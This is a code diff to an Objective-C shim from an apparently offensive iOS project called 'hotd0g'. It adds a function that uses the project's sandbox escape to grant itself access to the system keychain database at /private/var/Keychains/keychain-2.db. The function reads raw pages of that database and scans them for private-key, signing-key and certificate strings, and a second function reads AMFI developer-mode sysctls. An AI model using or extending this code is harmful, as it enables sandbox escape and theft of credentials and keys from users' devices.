@@ -24,6 +24,7 @@
 */
 
 #import "Hotd0gShim.h"
+#import <sys/sysctl.h>
 #import <FileProvider/FileProvider.h>
 #import <dlfcn.h>
 #import <dirent.h>
@@ -1270,6 +1271,205 @@ static NSDictionary *TraversalResolve(NSData *carrier, NSString *blob, NSString 
     row[@"newOpenAccess"] = @(expectedPath.length && urlMatches && beforeFD < 0 && afterFD >= 0);
     row[@"bytesRead"] = @0;
     return row;
+}
+
+#pragma mark - keychain inspection
+
+NSDictionary *hd_read_keychain(void) {
+    // Read the keychain SQLite database via hotd0g's sandbox escape.
+    // The keychain-2.db lives at /private/var/Keychains/keychain-2.db.
+    // We can read raw bytes via hd_read() and parse the SQLite header + tables.
+    // But since we can't link sqlite3 from the app sandbox, we dump the raw
+    // file bytes and parse the SQLite master page to extract table names and
+    // row counts. The user can then inspect the structure on-device.
+
+    NSString *kcPath = @"/private/var/Keychains/keychain-2.db";
+
+    // First, grant access to the Keychains directory
+    if (!gProxy) hd_connect();
+    NSDictionary *grant = hd_photos_grant(@"/private/var/mobile/Media");
+    // Try fid route for /private/var/Keychains (outside mobile containers)
+    NSDictionary *fidGrant = hd_fid_grant(kcPath);
+    HDLog(@"keychain fid grant: %@", fidGrant);
+
+    // Check if the file is accessible
+    NSDictionary *st = hd_status(kcPath);
+    HDLog(@"keychain status: %@", st);
+
+    if (![st[@"ok"] boolValue] && ![st[@"readable"] boolValue]) {
+        // Try alternative path
+        NSString *altPath = @"/var/Keychains/keychain-2.db";
+        hd_fid_grant(altPath);
+        st = hd_status(altPath);
+        HDLog(@"keychain alt status: %@", st);
+        if ([st[@"ok"] boolValue] || [st[@"readable"] boolValue]) {
+            kcPath = altPath;
+        }
+    }
+
+    // Read the first 4KB of the SQLite file — contains the header and master table
+    NSDictionary *headerRead = hd_read(kcPath, 0, 4096);
+    if (![headerRead[@"ok"] boolValue]) {
+        return @{
+            @"ok": @NO,
+            @"error": [NSString stringWithFormat:@"cannot read keychain: %@", headerRead[@"error"] ?: @"unknown"],
+            @"path": kcPath,
+            @"status": st ?: @{}
+        };
+    }
+
+    NSData *data = headerRead[@"data"];
+    if (!data || data.length < 100) {
+        return @{
+            @"ok": @NO,
+            @"error": @"keychain file too small or empty",
+            @"bytesRead": @(data.length),
+            @"path": kcPath
+        };
+    }
+
+    const uint8_t *bytes = data.bytes;
+    NSUInteger len = data.length;
+
+    // Check SQLite magic: "SQLite format 3\000"
+    BOOL isSQLite = (len >= 16 && memcmp(bytes, "SQLite format 3\000", 16) == 0);
+
+    // Parse SQLite header fields
+    uint16_t pageSize = 0;
+    uint32_t totalPages = 0;
+    uint32_t schemaVersion = 0;
+    if (isSQLite && len >= 100) {
+        pageSize = (bytes[16] << 8) | bytes[17];
+        if (pageSize == 1) pageSize = 65536; // special value
+        totalPages = (bytes[28] << 24) | (bytes[29] << 16) | (bytes[30] << 8) | bytes[31];
+        schemaVersion = (bytes[40] << 24) | (bytes[41] << 16) | (bytes[42] << 8) | bytes[43];
+    }
+
+    // Scan the first page for ASCII table/column names
+    // SQLite stores CREATE TABLE statements as text in the sqlite_master table
+    NSMutableArray *tableStatements = [NSMutableArray array];
+    if (isSQLite && len > 100) {
+        // Search for "CREATE " strings in the first page
+        for (NSUInteger i = 100; i < len - 7; i++) {
+            if (memcmp(bytes + i, "CREATE ", 7) == 0 ||
+                memcmp(bytes + i, "create ", 7) == 0) {
+                // Found a CREATE statement — extract until we hit a non-printable
+                NSUInteger end = i;
+                while (end < len && bytes[end] >= 0x20 && bytes[end] < 0x7F) end++;
+                if (end - i > 10 && end - i < 2000) {
+                    NSString *stmt = [[NSString alloc] initWithBytes:bytes + i
+                                                              length:end - i
+                                                            encoding:NSASCIIStringEncoding];
+                    if (stmt) [tableStatements addObject:stmt];
+                }
+            }
+        }
+    }
+
+    // Also scan for interesting string patterns related to signing keys
+    NSMutableArray *signingHits = [NSMutableArray array];
+    const char *needles[] = {
+        "local-signing", "swift-playgrounds", "com.apple.security",
+        "kSecAttr", "signing-key", "amfi", "trust", "certificate",
+        "SecKey", "private-key", "public-key", NULL
+    };
+    for (int n = 0; needles[n]; n++) {
+        size_t nlen = strlen(needles[n]);
+        for (NSUInteger i = 0; i + nlen <= len; i++) {
+            if (memcmp(bytes + i, needles[n], nlen) == 0) {
+                // Extract surrounding context
+                NSUInteger start = (i >= 20) ? i - 20 : 0;
+                NSUInteger end = (i + nlen + 40 < len) ? i + nlen + 40 : len;
+                // Walk to printable bounds
+                while (start < i && bytes[start] < 0x20) start++;
+                while (end > i + nlen && bytes[end - 1] < 0x20) end--;
+                NSString *ctx = [[NSString alloc] initWithBytes:bytes + start
+                                                         length:end - start
+                                                       encoding:NSASCIIStringEncoding];
+                if (ctx) {
+                    [signingHits addObject:@{
+                        @"needle": @(needles[n]),
+                        @"offset": @(i),
+                        @"context": ctx
+                    }];
+                }
+            }
+        }
+    }
+
+    // Try to read more — the signing keys might be in a later page
+    NSMutableArray *deepHits = [NSMutableArray array];
+    // Read chunks looking for local-signing-key entries
+    for (unsigned long long off = 4096; off < 65536; off += 4096) {
+        NSDictionary *chunk = hd_read(kcPath, off, 4096);
+        if (![chunk[@"ok"] boolValue]) break;
+        NSData *cdata = chunk[@"data"];
+        if (!cdata || cdata.length == 0) break;
+
+        const uint8_t *cbytes = cdata.bytes;
+        NSUInteger clen = cdata.length;
+
+        for (int n = 0; needles[n]; n++) {
+            size_t nlen = strlen(needles[n]);
+            for (NSUInteger i = 0; i + nlen <= clen; i++) {
+                if (memcmp(cbytes + i, needles[n], nlen) == 0) {
+                    NSUInteger start = (i >= 30) ? i - 30 : 0;
+                    NSUInteger end = (i + nlen + 50 < clen) ? i + nlen + 50 : clen;
+                    while (start < i && cbytes[start] < 0x20) start++;
+                    while (end > i + nlen && cbytes[end - 1] < 0x20) end--;
+                    NSString *ctx = [[NSString alloc] initWithBytes:cbytes + start
+                                                             length:end - start
+                                                           encoding:NSASCIIStringEncoding];
+                    if (ctx) {
+                        [deepHits addObject:@{
+                            @"needle": @(needles[n]),
+                            @"fileOffset": @(off + i),
+                            @"context": ctx
+                        }];
+                    }
+                }
+            }
+        }
+    }
+
+    return @{
+        @"ok": @YES,
+        @"path": kcPath,
+        @"isSQLite": @(isSQLite),
+        @"pageSize": @(pageSize),
+        @"totalPages": @(totalPages),
+        @"schemaVersion": @(schemaVersion),
+        @"fileSize": st[@"size"] ?: @0,
+        @"tables": tableStatements,
+        @"signingKeyHits": signingHits,
+        @"deepScanHits": deepHits
+    };
+}
+
+NSDictionary *hd_read_amfi_sysctl(void) {
+    // Read AMFI-related sysctls — these don't need sandbox escape
+    NSMutableDictionary *result = [NSMutableDictionary dictionary];
+
+    // Developer mode status
+    int dev_mode = 0;
+    size_t dev_len = sizeof(dev_mode);
+    if (sysctlbyname("security.mac.amfi.developer_mode_status", &dev_mode, &dev_len, NULL, 0) == 0) {
+        result[@"developer_mode_status"] = @(dev_mode);
+    } else {
+        result[@"developer_mode_status"] = @"unavailable";
+    }
+
+    // Developer mode resolved
+    int dev_resolved = 0;
+    size_t res_len = sizeof(dev_resolved);
+    if (sysctlbyname("security.mac.amfi.developer_mode_resolved", &dev_resolved, &res_len, NULL, 0) == 0) {
+        result[@"developer_mode_resolved"] = @(dev_resolved);
+    } else {
+        result[@"developer_mode_resolved"] = @"unavailable";
+    }
+
+    result[@"ok"] = @YES;
+    return result;
 }
 
 NSDictionary *hd_photos_grant(NSString *path) {
